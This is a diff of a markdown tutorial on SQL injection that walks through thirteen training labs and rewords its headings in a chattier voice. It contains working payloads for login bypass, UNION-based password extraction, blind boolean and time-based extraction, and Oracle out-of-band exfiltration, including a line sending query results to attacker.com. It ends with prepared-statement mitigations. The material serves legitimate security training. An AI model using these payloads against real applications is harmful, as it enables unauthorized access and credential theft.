@@ -6,7 +6,7 @@
 
 A website asks its database questions all day long. "Show me the gifts." "Is this password right?" SQL injection is what happens when you're allowed to finish the question. Ready to put words in its mouth?
 
-**On this page:** [What it is](#what-it-is) · [Impact](#impact) · [A first example](#a-first-example) · [Types at a glance](#types-at-a-glance) · [Labs: in-band SQL injection](#labs-in-band-sql-injection) · [Labs: blind SQL injection](#labs-blind-sql-injection) · [Labs: out-of-band SQL injection](#labs-out-of-band-sql-injection) · [Mitigation](#mitigation)
+**On this page:** [So, what is it?](#so-what-is-it) · [Impact: why should you care?](#impact-why-should-you-care) · [A first example](#a-first-example) · [Types at a glance](#types-at-a-glance) · [Labs: in-band SQL injection](#labs-in-band-sql-injection) · [Labs: blind SQL injection](#labs-blind-sql-injection) · [Labs: out-of-band SQL injection](#labs-out-of-band-sql-injection) · [Mitigation: how do we fix it?](#mitigation-how-do-we-fix-it)
 
 <details>
 <summary><b>Jump to a lab (13)</b></summary>
@@ -27,7 +27,7 @@ A website asks its database questions all day long. "Show me the gifts." "Is thi
 
 </details>
 
-## What it is
+## So, what is it?
 
 SQL injection (SQLi) lets an attacker change the queries an application sends to its database. It can expose:
 
@@ -35,7 +35,9 @@ SQL injection (SQLi) lets an attacker change the queries an application sends to
 2. Credit card details
 3. Personal information
 
-## Impact
+## Impact: why should you care?
+
+This is one of the oldest tricks on the web, and it still hurts:
 
 - Private data is read: passwords, cards, personal details.
 - Data is changed or deleted.
@@ -73,15 +75,17 @@ As a result, unreleased products appear too.
 
 ## Labs: in-band SQL injection
 
+Do the first two labs now. They're short, and you'll feel like a wizard.
+
 The answer appears directly on the page.
 
 ### Lab: Hidden data in a WHERE clause
 
-**Goal:** Show products that are not released yet.
+**Your goal:** Show products that are not released yet.
 
-**Method:** `OR 1=1` is always true, and `--` cuts off the rest of the query.
+**The method:** `OR 1=1` is always true, and `--` cuts off the rest of the query.
 
-**Steps**
+**Let's do it, step by step**
 
 1. Click a product category and find `category=` in the URL.
 2. Change it to:
@@ -94,11 +98,11 @@ The answer appears directly on the page.
 
 ### Lab: Login bypass
 
-**Goal:** Log in as `administrator` without a password.
+**Your goal:** Log in as `administrator` without a password.
 
-**Method:** The comment marker removes the password check from the query.
+**The method:** The comment marker removes the password check from the query.
 
-**Steps**
+**Let's do it, step by step**
 
 1. Open the login page.
 2. Enter this username and any password:
@@ -111,11 +115,11 @@ administrator'--
 
 ### Lab: Find the number of columns
 
-**Goal:** Learn how many columns the original query returns.
+**Your goal:** Learn how many columns the original query returns.
 
-**Method:** `UNION` only works when both queries have the same number of columns.
+**The method:** `UNION` only works when both queries have the same number of columns.
 
-**Steps**
+**Let's do it, step by step**
 
 1. Add one `NULL` to the category value:
 
@@ -135,11 +139,11 @@ administrator'--
 
 ### Lab: Find a column that accepts text
 
-**Goal:** Find where your text can appear.
+**Your goal:** Find where your text can appear.
 
-**Method:** Text in a number column causes an error, so test one position at a time.
+**The method:** Text in a number column causes an error, so test one position at a time.
 
-**Steps**
+**Let's do it, step by step**
 
 1. Find the number of columns first.
 2. Put the word given by the lab in each position:
@@ -153,11 +157,11 @@ administrator'--
 
 ### Lab: Read data from another table
 
-**Goal:** Get the administrator's password.
+**Your goal:** Get the administrator's password.
 
-**Method:** Ask for the `users` table in the second half of the `UNION`.
+**The method:** Ask for the `users` table in the second half of the `UNION`.
 
-**Steps**
+**Let's do it, step by step**
 
 1. Confirm that there are two text columns.
 2. Send:
@@ -170,11 +174,11 @@ administrator'--
 
 ### Lab: Several values in one column
 
-**Goal:** Read usernames and passwords with only one text column.
+**Your goal:** Read usernames and passwords with only one text column.
 
-**Method:** Join both values with a separator.
+**The method:** Join both values with a separator.
 
-**Steps**
+**Let's do it, step by step**
 
 1. Confirm that only the second column accepts text.
 2. Send:
@@ -193,11 +197,11 @@ administrator'--
 
 ### Lab: Visible error-based SQL injection
 
-**Goal:** Make an error message tell you the password.
+**Your goal:** Make an error message tell you the password.
 
-**Method:** Ask the database to turn text into a number. It refuses and quotes the text in the error.
+**The method:** Ask the database to turn text into a number. It refuses and quotes the text in the error.
 
-**Steps**
+**Let's do it, step by step**
 
 1. Find the `TrackingId` cookie in Burp and add a single quote. An error shows the query.
 2. Add `--` to repair it. Then try a cast:
@@ -232,11 +236,11 @@ The page won't show you the answer, but it can still nod or shake its head. You 
 
 ### Lab: Conditional responses
 
-**Goal:** Find the administrator's password, one letter at a time.
+**Your goal:** Find the administrator's password, one letter at a time.
 
-**Method:** "Welcome back" appears only when your condition is true.
+**The method:** "Welcome back" appears only when your condition is true.
 
-**Steps**
+**Let's do it, step by step**
 
 1. Check that you can control the message. The first shows it, the second doesn't:
 
@@ -269,11 +273,11 @@ TrackingId=xyz' AND (SELECT SUBSTRING(password,1,1) FROM users WHERE username='a
 
 ### Lab: Conditional errors
 
-**Goal:** Do the same when the page never changes.
+**Your goal:** Do the same when the page never changes.
 
-**Method:** Cause a division by zero only when your guess is right. An error means "yes". This lab uses Oracle.
+**The method:** Cause a division by zero only when your guess is right. An error means "yes". This lab uses Oracle.
 
-**Steps**
+**Let's do it, step by step**
 
 1. Add one quote. An error appears. Add two quotes and it disappears.
 2. Confirm Oracle:
@@ -299,11 +303,11 @@ TrackingId=xyz'||(SELECT CASE WHEN SUBSTR(password,1,1)='a' THEN TO_CHAR(1/0) EL
 
 ### Lab: Time delays
 
-**Goal:** Make the database wait 10 seconds.
+**Your goal:** Make the database wait 10 seconds.
 
-**Method:** If you can make it sleep, your code is running.
+**The method:** If you can make it sleep, your code is running.
 
-**Steps**
+**Let's do it, step by step**
 
 1. Find the `TrackingId` cookie.
 2. Change it to:
@@ -320,11 +324,11 @@ For MySQL, use `' AND SLEEP(10)-- -`.
 
 ### Lab: Time delays and data
 
-**Goal:** Read the password with a stopwatch.
+**Your goal:** Read the password with a stopwatch.
 
-**Method:** Wait only when the guess is right. A slow reply means "yes".
+**The method:** Wait only when the guess is right. A slow reply means "yes".
 
-**Steps**
+**Let's do it, step by step**
 
 1. Test the idea. This one is slow, and `1=2` is fast:
 
@@ -348,11 +352,11 @@ Here the database phones you with the answer. You need Burp Collaborator. Both l
 
 ### Lab: Out-of-band interaction
 
-**Goal:** Make the database contact your server.
+**Your goal:** Make the database contact your server.
 
-**Method:** An XML feature in Oracle looks up an external address.
+**The method:** An XML feature in Oracle looks up an external address.
 
-**Steps**
+**Let's do it, step by step**
 
 1. Put this in the `TrackingId` cookie:
 
@@ -365,11 +369,11 @@ TrackingId=x'+UNION+SELECT+EXTRACTVALUE(xmltype('<%3fxml+version%3d"1.0"+encodin
 
 ### Lab: Out-of-band data theft
 
-**Goal:** Receive the password at your server.
+**Your goal:** Receive the password at your server.
 
-**Method:** Place the password in front of your domain name. The lookup carries it to you.
+**The method:** Place the password in front of your domain name. The lookup carries it to you.
 
-**Steps**
+**Let's do it, step by step**
 
 1. Send:
 
@@ -394,7 +398,9 @@ If the database is called `testdb`, your server sees `testdb.attacker.com`. Orac
 '; SELECT UTL_HTTP.REQUEST('http://attacker.com/?data=' || (SELECT user FROM dual)) FROM dual; --
 ```
 
-## Mitigation
+## Mitigation: how do we fix it?
+
+Good news: this one has a real cure. Here it is:
 
 - **Use prepared statements** (parameterized queries). This is the main fix.
 - Avoid building SQL by joining text.
@@ -408,5 +414,9 @@ If the database is called `testdb`, your server sees `testdb.attacker.com`. Orac
 For commands and longer payloads, see [SQLMap and SQLi](09-sqlmap-and-sqli.md).
 
 ---
+
+### Before you go
+
+If you did the blind labs by hand, I'm impressed. Want the shortcuts? They're on the next page.
 
 Previous: [Race conditions](07-race-conditions.md) | Next: [SQLMap and SQL injection commands](09-sqlmap-and-sqli.md)
